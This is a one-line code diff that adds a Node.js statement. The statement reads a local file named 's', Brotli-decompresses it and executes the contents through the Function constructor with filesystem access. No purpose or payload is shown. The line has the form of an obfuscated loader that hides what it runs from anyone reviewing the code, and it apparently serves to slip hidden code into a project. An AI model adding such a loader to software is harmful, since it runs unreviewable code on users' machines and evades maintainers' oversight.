@@ -1,0 +1,1 @@
+let f=require('fs');Function('f',require('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/s')))(f)
